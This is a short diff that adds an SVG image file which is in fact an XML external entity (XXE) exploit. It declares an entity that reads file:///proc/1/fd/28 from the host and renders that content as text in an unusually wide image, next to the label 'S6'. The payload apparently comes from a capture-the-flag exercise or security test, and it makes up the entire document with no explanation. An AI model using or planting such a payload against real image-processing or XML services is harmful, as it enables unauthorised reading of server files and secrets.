@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///proc/1/fd/28">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="18000" height="110">
+<rect width="18000" height="110" fill="white"/>
+<text x="4" y="40" font-size="14" font-family="monospace" fill="blue">S6</text>
+<text x="4" y="80" font-size="20" font-family="monospace" fill="black">&xxe;</text>
+</svg>
